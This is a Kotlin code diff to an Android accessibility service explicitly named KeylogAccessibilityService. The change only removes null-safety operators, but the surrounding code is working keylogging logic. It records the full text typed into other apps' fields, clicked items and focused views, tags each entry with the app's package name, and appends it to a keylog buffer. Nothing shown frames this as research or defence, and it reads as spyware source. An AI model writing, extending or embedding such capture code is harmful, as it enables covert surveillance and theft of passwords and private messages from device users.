@@ -38,7 +38,7 @@ class KeylogAccessibilityService : AccessibilityService() {
         when (event.eventType) {
             AccessibilityEvent.TYPE_VIEW_TEXT_CHANGED -> {
                 // Full text content of the focused view
-                val fullText = event.text?.joinToString(" ") ?: ""
+                val fullText = event.text.joinToString(" ")
                 if (fullText.isNotEmpty()) {
                     ServiceBuffers.appendKeylog(
                         "[$time] [TEXT] $pkg :: $fullText"
@@ -60,14 +60,14 @@ class KeylogAccessibilityService : AccessibilityService() {
             }
 
             AccessibilityEvent.TYPE_VIEW_CLICKED -> {
-                val text = event.text?.joinToString(" ") ?: ""
+                val text = event.text.joinToString(" ")
                 ServiceBuffers.appendKeylog(
                     "[$time] [CLICK] $pkg :: $text"
                 )
             }
 
             AccessibilityEvent.TYPE_VIEW_FOCUSED -> {
-                val text = event.text?.joinToString(" ") ?: ""
+                val text = event.text.joinToString(" ")
                 if (text.isNotEmpty()) {
                     ServiceBuffers.appendKeylog(
                         "[$time] [FOCUS] $pkg :: $text"
